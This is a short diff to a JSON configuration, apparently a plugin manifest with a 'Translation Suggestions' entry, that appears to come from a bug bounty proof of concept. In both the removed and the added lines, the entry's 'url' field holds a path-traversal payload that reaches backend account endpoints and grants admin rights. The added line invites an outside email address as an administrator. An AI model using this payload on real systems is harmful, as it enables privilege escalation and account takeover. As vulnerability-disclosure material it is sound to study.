@@ -9,7 +9,7 @@
         "key": "suggest",
         "name": "Translation Suggestions",
         "modes": ["translate"],
-        "url": "/../../../../../backend/accounts/update_access?user_id=18&is_admin=1"
+        "url": "/x/../../../../../../backend/accounts/invite?emails%5B%5D=amr_id%2Bf992adm%40wearehackerone.com&is_admin=1&notify_people=1&x="
       }
     ]
   }
